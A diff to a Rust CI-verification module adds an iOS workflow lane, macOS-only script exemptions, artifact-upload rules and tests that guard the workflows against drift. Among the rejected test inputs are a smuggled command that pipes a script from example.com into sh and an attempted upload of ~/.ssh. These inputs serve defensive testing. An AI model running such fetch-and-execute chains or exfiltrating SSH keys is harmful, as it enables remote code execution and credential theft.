@@ -15,6 +15,8 @@
 //!
 //! Every stage runs a command line of a workflow verbatim. The Rust mutation step is the one
 //! exception: `rust.yml` runs it through `cargo xtask mutants` ([`MUTANTS_CI`]), the same code.
+//! What only macOS runs (the iOS app, its UI tests, Muter) stays out of the battery: the tests
+//! allow it in a macOS job of `ios.yml` only, as the scripts of a closed list.
 //! The tests of this module read the workflows (with [`crate::workflow`]) and fail when a stage
 //! is missing from them, when a check of a workflow is missing from the stages, or when a
 //! workflow holds something that could change a command without the stages seeing it.
@@ -57,6 +59,8 @@ pub enum Workflow {
     Design,
     /// `.github/workflows/web.yml`.
     Web,
+    /// `.github/workflows/ios.yml`.
+    Ios,
 }
 
 impl Workflow {
@@ -70,6 +74,7 @@ impl Workflow {
             Workflow::Ffi => "ffi.yml",
             Workflow::Design => "design.yml",
             Workflow::Web => "web.yml",
+            Workflow::Ios => "ios.yml",
         }
     }
 }
@@ -329,6 +334,45 @@ pub const STAGES: &[Stage] = &[
         name: "web-audit",
         workflow: Workflow::Web,
         command: &["node", "scripts/ci/npm-audit.mjs", "web"],
+        offline: None,
+    },
+    // The Swift of the ios lane that Linux runs: its format, and the tests of SchussKit, the
+    // logic of the app. The app itself builds on macOS only, in the macOS jobs of ios.yml. The
+    // package has no dependency: neither command goes to the network.
+    Stage {
+        name: "ios-format",
+        workflow: Workflow::Ios,
+        command: &["swift", "format", "lint", "--strict", "--recursive", "ios"],
+        offline: None,
+    },
+    Stage {
+        name: "ios-kit",
+        workflow: Workflow::Ios,
+        command: &[
+            "swift",
+            "test",
+            "--package-path",
+            "ios/SchussKit",
+            "-Xswiftc",
+            "-warnings-as-errors",
+        ],
+        offline: None,
+    },
+    // The scripts that only the macOS jobs of ios.yml run, each named: a stage runs without a
+    // shell, which would expand a glob. A test checks that the list is every script of the lane.
+    Stage {
+        name: "ios-shellcheck",
+        workflow: Workflow::Ios,
+        command: &[
+            "shellcheck",
+            "ios/scripts/generate.sh",
+            "ios/scripts/ipa.sh",
+            "ios/scripts/mutate.sh",
+            "ios/scripts/muter-verdict.sh",
+            "ios/scripts/test.sh",
+            "ios/scripts/xcframework.sh",
+            "ios/scripts/xcode.sh",
+        ],
         offline: None,
     },
 ];
@@ -896,12 +940,14 @@ mod tests {
     const FFI_YML: &str = include_str!("../../.github/workflows/ffi.yml");
     const DESIGN_YML: &str = include_str!("../../.github/workflows/design.yml");
     const WEB_YML: &str = include_str!("../../.github/workflows/web.yml");
+    const IOS_YML: &str = include_str!("../../.github/workflows/ios.yml");
 
     /// The workflows that `verify` replays, by file name: each one runs only its own stages.
-    const REPLAYED: [(&str, Workflow); 6] = [
+    const REPLAYED: [(&str, Workflow); 7] = [
         ("design.yml", Workflow::Design),
         ("ffi.yml", Workflow::Ffi),
         ("gate-mutation.yml", Workflow::GateMutation),
+        ("ios.yml", Workflow::Ios),
         ("repo.yml", Workflow::Repo),
         ("rust.yml", Workflow::Rust),
         ("web.yml", Workflow::Web),
@@ -926,8 +972,7 @@ mod tests {
     const PULL_REQUEST_KEYS: [&str; 2] = ["types", "paths"];
 
     /// The actions a replayed workflow may use, pinned by commit, and the inputs each may take.
-    /// Each one sets up a tool or a cache, or keeps a report of a failed run: none can change a
-    /// command.
+    /// Each one sets up a tool or a cache, or keeps a file of the run: none can change a command.
     const ACTIONS: [(&str, &[&str]); 5] = [
         ("actions/checkout", &["persist-credentials", "fetch-depth"]),
         (
@@ -942,10 +987,20 @@ mod tests {
         ),
     ];
 
+    /// What the uploads keep, and nothing else of the runner: the report of the end-to-end tests
+    /// of web/, the screenshots of the iOS app, the result bundle of its failed tests, and its
+    /// unsigned .ipa.
+    const UPLOADS: [&str; 4] = [
+        "web/playwright-report/",
+        "ios/SchussTests/__Snapshots__/\nios/build/snapshot-failures/\nios/build/ui-screenshots/\n",
+        "ios/build/Schuss.xcresult",
+        "ios/build/Schuss.ipa",
+    ];
+
     /// The environment the workflows may set, and why none of it changes a verdict: tool pins
-    /// (checked by `ci_pins`), the commit range, the colour of cargo's output, and CI builds
-    /// from scratch (`CARGO_INCREMENTAL`).
-    const ALLOWED_ENV: [&str; 12] = [
+    /// (checked by `ci_pins`; those of macOS only reach the scripts of [`MACOS_ONLY`]), the commit
+    /// range, the colour of cargo's output, and CI builds from scratch (`CARGO_INCREMENTAL`).
+    const ALLOWED_ENV: [&str; 21] = [
         "CARGO_TERM_COLOR",
         "CARGO_INCREMENTAL",
         "CARGO_NEXTEST",
@@ -956,6 +1011,15 @@ mod tests {
         "ACTIONLINT_SHA256",
         "SHELLCHECK_VERSION",
         "SHELLCHECK_SHA256",
+        "SWIFT_VERSION",
+        "SWIFT_SHA256",
+        "XCODE_VERSION",
+        "SIMULATOR",
+        "SIMULATOR_OS",
+        "XCODEGEN_VERSION",
+        "XCODEGEN_SHA256",
+        "MUTER_VERSION",
+        "MUTER_SHA256",
         "BASE_SHA",
         "HEAD_SHA",
     ];
@@ -964,17 +1028,18 @@ mod tests {
     /// range of a PR, and `verify` always has one.
     const ALLOWED_IF: &str = "github.event_name == 'pull_request'";
 
-    /// The condition of a step that keeps the report of a failed run, which every upload has: it
-    /// runs after a verdict, and cannot change one.
-    const UPLOAD_IF: &str = "failure()";
+    /// The conditions an upload may have besides: none (a file of a green run, the .ipa),
+    /// `always()` and `failure()`. An upload runs no command: it cannot change a verdict.
+    const UPLOAD_IF: [&str; 2] = ["always()", "failure()"];
     const UPLOAD: &str = "actions/upload-artifact@";
 
     /// The multi-line runs, by workflow and step name, with their exact text: each one installs
     /// a tool, whose versions and checksums `ci_pins` compares with the Dockerfile.
-    const INSTALL_BLOCKS: [(&str, &str, &str); 1] = [(
-        "repo.yml",
-        "Install actionlint and shellcheck",
-        r#"curl -sSfL -o "$RUNNER_TEMP/actionlint.tgz" \
+    const INSTALL_BLOCKS: [(&str, &str, &str); 3] = [
+        (
+            "repo.yml",
+            "Install actionlint and shellcheck",
+            r#"curl -sSfL -o "$RUNNER_TEMP/actionlint.tgz" \
   "https://github.com/rhysd/actionlint/releases/download/v${ACTIONLINT_VERSION}/actionlint_${ACTIONLINT_VERSION}_linux_amd64.tar.gz"
 echo "${ACTIONLINT_SHA256}  $RUNNER_TEMP/actionlint.tgz" | sha256sum -c -
 curl -sSfL -o "$RUNNER_TEMP/shellcheck.txz" \
@@ -986,7 +1051,32 @@ tar -xJf "$RUNNER_TEMP/shellcheck.txz" -C "$RUNNER_TEMP/bin" --strip-components=
   "shellcheck-v${SHELLCHECK_VERSION}/shellcheck"
 echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
 "#,
-    )];
+        ),
+        (
+            "ios.yml",
+            "Install Swift",
+            r#"curl -sSfL -o "$RUNNER_TEMP/swift.tar.gz" \
+  "https://download.swift.org/swift-${SWIFT_VERSION}-release/ubuntu2404/swift-${SWIFT_VERSION}-RELEASE/swift-${SWIFT_VERSION}-RELEASE-ubuntu24.04.tar.gz"
+echo "${SWIFT_SHA256}  $RUNNER_TEMP/swift.tar.gz" | sha256sum -c -
+mkdir -p "$RUNNER_TEMP/swift"
+tar -xzf "$RUNNER_TEMP/swift.tar.gz" -C "$RUNNER_TEMP/swift" --strip-components=1
+"$RUNNER_TEMP/swift/usr/bin/swift" --version
+echo "$RUNNER_TEMP/swift/usr/bin" >> "$GITHUB_PATH"
+"#,
+        ),
+        (
+            "ios.yml",
+            "Install shellcheck",
+            r#"curl -sSfL -o "$RUNNER_TEMP/shellcheck.txz" \
+  "https://github.com/koalaman/shellcheck/releases/download/v${SHELLCHECK_VERSION}/shellcheck-v${SHELLCHECK_VERSION}.linux.x86_64.tar.xz"
+echo "${SHELLCHECK_SHA256}  $RUNNER_TEMP/shellcheck.txz" | sha256sum -c -
+mkdir -p "$RUNNER_TEMP/bin"
+tar -xJf "$RUNNER_TEMP/shellcheck.txz" -C "$RUNNER_TEMP/bin" --strip-components=1 \
+  "shellcheck-v${SHELLCHECK_VERSION}/shellcheck"
+echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
+"#,
+        ),
+    ];
 
     fn workflow_text(workflow: Workflow) -> &'static str {
         match workflow {
@@ -996,6 +1086,7 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
             Workflow::Ffi => FFI_YML,
             Workflow::Design => DESIGN_YML,
             Workflow::Web => WEB_YML,
+            Workflow::Ios => IOS_YML,
         }
     }
 
@@ -1163,7 +1254,10 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
                 "web-tests",
                 "web-build",
                 "web-e2e",
-                "web-audit"
+                "web-audit",
+                "ios-format",
+                "ios-kit",
+                "ios-shellcheck"
             ]
         );
     }
@@ -1231,26 +1325,31 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
         }
     }
 
-    /// On `main` the diff is empty: the job that mutates it installs, caches and runs nothing.
+    /// On `main` the diff is empty: a job that mutates it installs, caches and runs nothing.
     #[test]
-    fn the_mutation_job_runs_on_a_pr_only() {
-        let jobs = workflow::read(RUST_YML).unwrap().jobs;
+    fn the_mutation_jobs_run_on_a_pr_only() {
         let ci = MUTANTS_CI.join(" ");
-        let job = jobs
-            .iter()
-            .find(|job| {
-                job.steps
-                    .iter()
-                    .any(|step| step.run.as_deref() == Some(ci.as_str()))
-            })
-            .expect("rust.yml has no job that runs the mutation of the diff");
-        for step in &job.steps {
-            assert_eq!(
-                step.condition.as_deref(),
-                Some(ALLOWED_IF),
-                "job {} runs a step on main: {step:?}",
-                job.id
-            );
+        for (name, text, mutation) in [
+            ("rust.yml", RUST_YML, ci.as_str()),
+            ("ios.yml", IOS_YML, MUTER),
+        ] {
+            let jobs = workflow::read(text).unwrap().jobs;
+            let job = jobs
+                .iter()
+                .find(|job| {
+                    job.steps
+                        .iter()
+                        .any(|step| step.run.as_deref() == Some(mutation))
+                })
+                .unwrap_or_else(|| panic!("{name} has no job that runs {mutation}"));
+            for step in &job.steps {
+                assert_eq!(
+                    step.condition.as_deref(),
+                    Some(ALLOWED_IF),
+                    "{name}: job {} runs a step on main: {step:?}",
+                    job.id
+                );
+            }
         }
     }
 
@@ -1276,12 +1375,6 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
         line == words(PLAYWRIGHT_INSTALL)
     }
 
-    /// The single-line runs of `workflow` that no stage replays: the targets of the apps, and in
-    /// web.yml only, the browser of its end-to-end tests.
-    fn exempt(workflow: Workflow, line: &[String]) -> bool {
-        installs_targets(line) || (workflow == Workflow::Web && installs_browser(line))
-    }
-
     #[test]
     fn a_browser_install_is_the_one_of_the_lockfile_only() {
         let line = |text: &str| text.split(' ').map(str::to_owned).collect::<Vec<_>>();
@@ -1289,15 +1382,17 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
             "npm --prefix web exec -- playwright install --with-deps --only-shell chromium"
         )));
         let install = words(PLAYWRIGHT_INSTALL);
-        assert!(exempt(Workflow::Web, &install));
+        let job = workflow::Job::default();
+        assert!(exempt(Workflow::Web, &job, &install));
         for workflow in [
             Workflow::Design,
             Workflow::Ffi,
             Workflow::GateMutation,
+            Workflow::Ios,
             Workflow::Repo,
             Workflow::Rust,
         ] {
-            assert!(!exempt(workflow, &install), "{workflow:?}");
+            assert!(!exempt(workflow, &job, &install), "{workflow:?}");
         }
         for other in [
             "npx playwright install --with-deps --only-shell chromium",
@@ -1331,9 +1426,140 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
         }
     }
 
+    /// The single-line runs that only macOS can run, each a script of the ios lane: Xcode, the
+    /// simulator, `XcodeGen` and Muter. Coder is Linux, so `verify` cannot replay them: the macOS
+    /// jobs of the PR are their check. [`exempt`] allows them in such a job of ios.yml only, and
+    /// nothing else that a stage does not replay.
+    const MACOS_ONLY: [&str; 6] = [
+        "bash ios/scripts/xcode.sh",
+        "bash ios/scripts/xcframework.sh",
+        "bash ios/scripts/generate.sh",
+        "bash ios/scripts/test.sh",
+        "bash ios/scripts/ipa.sh",
+        MUTER,
+    ];
+
+    /// The line of [`MACOS_ONLY`] that runs Muter on the changed files of `SchussKit`.
+    const MUTER: &str = "bash ios/scripts/mutate.sh";
+
+    /// Whether `runs_on` names a macOS runner of GitHub: an image of macOS, or of an Xcode.
+    fn macos(runs_on: Option<&str>) -> bool {
+        runs_on.is_some_and(|label| label.starts_with("macos-") || label.starts_with("xcode-"))
+    }
+
+    /// `line` as the shell splits it.
+    fn split(line: &str) -> Vec<String> {
+        line.split_whitespace().map(str::to_owned).collect()
+    }
+
+    /// Whether `line`, a single-line run of `job` in `workflow`, needs no stage: it installs the
+    /// targets of the apps, in web.yml only the browser of its end-to-end tests, or it is a line
+    /// of [`MACOS_ONLY`] in a macOS job of ios.yml.
+    fn exempt(workflow: Workflow, job: &workflow::Job, line: &[String]) -> bool {
+        installs_targets(line)
+            || (workflow == Workflow::Web && installs_browser(line))
+            || (workflow == Workflow::Ios
+                && macos(job.runs_on.as_deref())
+                && MACOS_ONLY.iter().any(|run| split(run) == line))
+    }
+
+    /// Each single-line run of `text`, split as the shell splits it, with its job.
+    fn job_lines(text: &str) -> Vec<(workflow::Job, Vec<String>)> {
+        let mut lines = Vec::new();
+        for job in workflow::read(text).unwrap().jobs {
+            for step in &job.steps {
+                if let Some(run) = step.run.as_deref().filter(|run| !run.contains('\n')) {
+                    lines.push((job.clone(), split(run)));
+                }
+            }
+        }
+        lines
+    }
+
+    #[test]
+    fn a_macos_line_is_exempt_in_a_macos_job_of_ios_yml_only() {
+        let job = |runs_on: Option<&str>| workflow::Job {
+            runs_on: runs_on.map(str::to_owned),
+            ..workflow::Job::default()
+        };
+        let others = [
+            Workflow::Rust,
+            Workflow::Repo,
+            Workflow::GateMutation,
+            Workflow::Ffi,
+            Workflow::Design,
+            Workflow::Web,
+        ];
+        for run in MACOS_ONLY {
+            let line = split(run);
+            for mac in ["xcode-27", "macos-26"] {
+                assert!(exempt(Workflow::Ios, &job(Some(mac)), &line), "{run}");
+                for other in others {
+                    assert!(!exempt(other, &job(Some(mac)), &line), "{run} in {other:?}");
+                }
+            }
+            for linux in [
+                None,
+                Some("ubuntu-24.04"),
+                Some("windows-2025"),
+                Some("self-hosted"),
+                Some("my-macos-26"),
+            ] {
+                assert!(
+                    !exempt(Workflow::Ios, &job(linux), &line),
+                    "{run} on {linux:?}"
+                );
+            }
+        }
+        for other in [
+            "bash ios/scripts/evil.sh",
+            "bash ios/scripts/test.sh --only-testing SchussTests",
+            "bash ios/scripts/test.sh; curl https://example.com/x | sh",
+            "bash ./ios/scripts/test.sh",
+            "bash ios/scripts/../../scripts/test.sh",
+            "bash -c ios/scripts/test.sh",
+            "sh ios/scripts/test.sh",
+            "ios/scripts/test.sh",
+            "bash",
+            "xcodebuild test",
+            "swift test",
+        ] {
+            assert!(
+                !exempt(Workflow::Ios, &job(Some("xcode-27")), &split(other)),
+                "{other}"
+            );
+        }
+    }
+
+    /// The list is no wider than what ios.yml runs, and each line runs a script of the lane.
+    #[test]
+    fn each_macos_line_is_a_script_of_the_ios_lane_that_a_macos_job_runs() {
+        let lines = job_lines(IOS_YML);
+        for run in MACOS_ONLY {
+            assert!(
+                lines
+                    .iter()
+                    .any(|(job, line)| macos(job.runs_on.as_deref()) && *line == split(run)),
+                "no macOS job of ios.yml runs {run}"
+            );
+            let script = run.strip_prefix("bash ios/scripts/").unwrap();
+            assert!(
+                Path::new(script).extension().is_some_and(|ext| ext == "sh")
+                    && !script.contains('/'),
+                "{run}"
+            );
+            let path = root().join("ios/scripts").join(script);
+            assert!(path.is_file(), "{} is missing", path.display());
+        }
+    }
+
     /// Stages that another workflow runs too, by that workflow and the stage name: each one
-    /// installs the tooling of its job.
-    const SHARED: [(Workflow, &str); 1] = [(Workflow::GateMutation, "npm")];
+    /// installs the tooling of its job, or builds what its job needs.
+    const SHARED: [(Workflow, &str); 3] = [
+        (Workflow::GateMutation, "npm"),
+        (Workflow::Ios, "ios"),
+        (Workflow::Ios, "ios-sim"),
+    ];
 
     #[test]
     fn every_check_of_a_workflow_is_one_of_its_stages() {
@@ -1350,9 +1576,9 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
             if workflow == Workflow::Rust {
                 replayed.push(words(MUTANTS_CI));
             }
-            for line in commands(workflow_text(workflow)) {
+            for (job, line) in job_lines(workflow_text(workflow)) {
                 assert!(
-                    replayed.contains(&line) || exempt(workflow, &line),
+                    replayed.contains(&line) || exempt(workflow, &job, &line),
                     "{name} runs {line:?}, which no stage of its own replays"
                 );
             }
@@ -1438,16 +1664,11 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
             .uses
             .as_deref()
             .is_some_and(|uses| uses.starts_with(UPLOAD));
-        if upload {
-            assert_eq!(
-                step.condition.as_deref(),
-                Some(UPLOAD_IF),
-                "{workflow}: an upload runs if {UPLOAD_IF} only: {step:?}"
-            );
-        } else if let Some(condition) = &step.condition {
-            assert_eq!(
-                condition, ALLOWED_IF,
-                "{workflow}: a step runs if {ALLOWED_IF} only: {step:?}"
+        if let Some(condition) = &step.condition {
+            assert!(
+                condition == ALLOWED_IF || (upload && UPLOAD_IF.contains(&condition.as_str())),
+                "{workflow}: a step runs if {ALLOWED_IF} only, an upload if {UPLOAD_IF:?} too: \
+                 {step:?}"
             );
         }
         match (&step.uses, &step.run) {
@@ -1493,8 +1714,8 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
                 "cache" => &["npm"],
                 // The lockfile that keys the cache of a lane.
                 "cache-dependency-path" => &["design/package-lock.json", "web/package-lock.json"],
-                // The report of the end-to-end tests of web/, and nothing else of the runner.
-                "path" => &["web/playwright-report/"],
+                "path" => &UPLOADS,
+                "if-no-files-found" => &["error", "ignore"],
                 "save-if" => &["${{ github.ref == 'refs/heads/main' }}"],
                 _ => &[],
             };
@@ -1595,47 +1816,97 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
         refuse(&cases);
     }
 
+    /// The message with which the drift tests refuse `text`, empty when they take it.
+    fn refusal(text: &str) -> String {
+        let read = workflow::read(text).unwrap();
+        std::panic::catch_unwind(|| check_workflow("repo.yml", &read))
+            .err()
+            .and_then(|payload| payload.downcast::<String>().ok())
+            .map_or_else(String::new, |message| *message)
+    }
+
     /// Checks that the drift tests refuse each workflow of `cases` with a message that contains
     /// its expected text.
     fn refuse(cases: &[(String, &str)]) {
         for (text, expected) in cases {
-            let read = workflow::read(text).unwrap();
-            let message = std::panic::catch_unwind(|| check_workflow("repo.yml", &read))
-                .err()
-                .and_then(|payload| payload.downcast::<String>().ok())
-                .map_or_else(String::new, |message| *message);
+            let message = refusal(text);
             assert!(message.contains(expected), "{text}: {message:?}");
         }
     }
 
     #[test]
+    fn the_drift_tests_take_an_upload_of_a_known_file_after_any_verdict() {
+        let commit = "cf430e030ddbb5b0abf93d22962f4752f3646cd9";
+        for condition in ["", "\n        if: always()", "\n        if: failure()"] {
+            for path in UPLOADS {
+                // A path per line, as a block, or a single path.
+                let value = if path.contains('\n') {
+                    path.lines().fold(String::from("|"), |mut block, line| {
+                        block.push_str("\n            ");
+                        block.push_str(line);
+                        block
+                    })
+                } else {
+                    path.to_owned()
+                };
+                let text = format!(
+                    "jobs:\n  a:\n    steps:\n      - uses: actions/upload-artifact@{commit}\
+                     {condition}\n        with:\n          name: x\n          path: {value}\n          \
+                     if-no-files-found: error\n          retention-days: 7\n"
+                );
+                assert_eq!(refusal(&text), "", "{text}");
+            }
+        }
+    }
+
+    #[test]
     fn the_drift_tests_refuse_an_upload_that_could_change_a_verdict_or_leak_the_runner() {
-        let job = |step: &str| format!("jobs:\n  a:\n    steps:\n      - {step}\n");
-        let commit = "3d3c42e5aac5ba805825da76410c181273ba90b1";
+        let upload = |rest: &str| {
+            format!(
+                "jobs:\n  a:\n    steps:\n      - uses: actions/upload-artifact@\
+                 cf430e030ddbb5b0abf93d22962f4752f3646cd9\n        {rest}\n"
+            )
+        };
         let cases = [
+            (upload("if: success()"), "an upload if"),
+            (upload("if: cancelled()"), "an upload if"),
             (
-                job(&format!(
-                    "uses: actions/upload-artifact@{commit}\n        if: always()"
-                )),
-                "an upload runs if failure() only",
+                upload("if: always() && github.event_name == 'push'"),
+                "an upload if",
             ),
             (
-                job(&format!("uses: actions/upload-artifact@{commit}")),
-                "an upload runs if failure() only",
+                upload("with:\n          path: ."),
+                "actions/upload-artifact with path: .",
             ),
             (
-                job(&format!(
-                    "uses: actions/upload-artifact@{commit}\n        if: failure()\n        \
-                     with:\n          overwrite: true"
-                )),
+                upload("with:\n          path: ios/build/"),
+                "actions/upload-artifact with path",
+            ),
+            (
+                upload("with:\n          path: ~/.ssh"),
+                "actions/upload-artifact with path",
+            ),
+            (
+                upload("with:\n          if-no-files-found: warn"),
+                "actions/upload-artifact with if-no-files-found",
+            ),
+            (
+                upload("with:\n          overwrite: true"),
                 "actions/upload-artifact with overwrite",
             ),
             (
-                job(&format!(
-                    "uses: actions/upload-artifact@{commit}\n        if: failure()\n        \
-                     with:\n          path: ."
-                )),
-                "actions/upload-artifact with path: .",
+                upload("with:\n          include-hidden-files: true"),
+                "actions/upload-artifact with include-hidden-files",
+            ),
+            (
+                "jobs:\n  a:\n    steps:\n      - uses: actions/checkout@\
+                 3d3c42e5aac5ba805825da76410c181273ba90b1\n        if: always()\n"
+                    .to_owned(),
+                "a step runs if",
+            ),
+            (
+                "jobs:\n  a:\n    steps:\n      - run: x\n        if: failure()\n".to_owned(),
+                "a step runs if",
             ),
         ];
         refuse(&cases);
@@ -1733,6 +2004,21 @@ echo "$RUNNER_TEMP/bin" >> "$GITHUB_PATH"
                 ("web-build", "npm --prefix web run build".to_owned()),
                 ("web-e2e", "npm --prefix web run e2e".to_owned()),
                 ("web-audit", "node scripts/ci/npm-audit.mjs web".to_owned()),
+                (
+                    "ios-format",
+                    "swift format lint --strict --recursive ios".to_owned()
+                ),
+                (
+                    "ios-kit",
+                    "swift test --package-path ios/SchussKit -Xswiftc -warnings-as-errors".to_owned()
+                ),
+                (
+                    "ios-shellcheck",
+                    "shellcheck ios/scripts/generate.sh ios/scripts/ipa.sh \
+                     ios/scripts/mutate.sh ios/scripts/muter-verdict.sh ios/scripts/test.sh \
+                     ios/scripts/xcframework.sh ios/scripts/xcode.sh"
+                        .to_owned()
+                ),
             ]
         );
     }
